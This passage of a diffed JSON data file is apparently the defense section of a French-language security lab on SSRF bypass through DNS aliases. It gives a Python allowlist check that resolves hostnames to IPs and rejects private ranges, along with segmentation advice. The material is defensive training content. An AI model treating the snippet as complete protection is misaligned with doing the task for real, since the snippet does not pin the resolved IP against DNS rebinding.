créent de nouveaux alias — ces deux informations vivent\n  souvent dans des systèmes différents, gérés par des équipes différentes.</p>",
+      "defenseHtml": "<h2>Défense</h2>\n<ul>\n<li><strong>Ne jamais filtrer un SSRF par liste noire de noms d'hôte.</strong> Filtrer par <strong>liste blanche</strong> de\n  destinations explicitement autorisées (et encore mieux, par adresse IP résolue, pas par nom) :</li>\n</ul>\n<pre><code class=\"language-python\">import ipaddress, socket\nfrom urllib.parse import urlparse\n\nALLOWED_HOSTS = {&quot;api.exemple-partenaire.com&quot;}  # liste blanche explicite, pas une liste noire\n\ndef is_allowed(url):\n    host = urlparse(url).hostname\n    if host not in ALLOWED_HOSTS:\n        return False\n    ip = ipaddress.ip_address(socket.gethostbyname(host))\n    return not (ip.is_private or ip.is_loopback or ip.is_link_local or ip.is_reserved)\n</code></pre>\n<ul>\n<li>Résoudre le nom d'hôte en adresse IP et vérifier CETTE adresse (pas la chaîne de caractères du\n  nom) contre les plages privées/loopback/link-local — un alias DNS ne change pas l'IP réelle du\n  service, donc cette vérification résiste au contournement par renommage.</li>\n<li>Isoler réellement les services internes au niveau réseau (segmentation, pare-feu, réseau Docker\n  dédié sans route vers l'extérieur) : la défense en profondeur signifie ne jamais compter sur un\n  SEUL filtre applicatif, aussi soigné soit-il, pour empêcher un pivot réseau.</li>\n<li>Nettoyer les alias DNS obsolètes dès qu'un service est renommé, plutôt que de les laisser \"au cas\n  où\" indéfiniment.</li>\n</ul>"
     }
   ]
 }
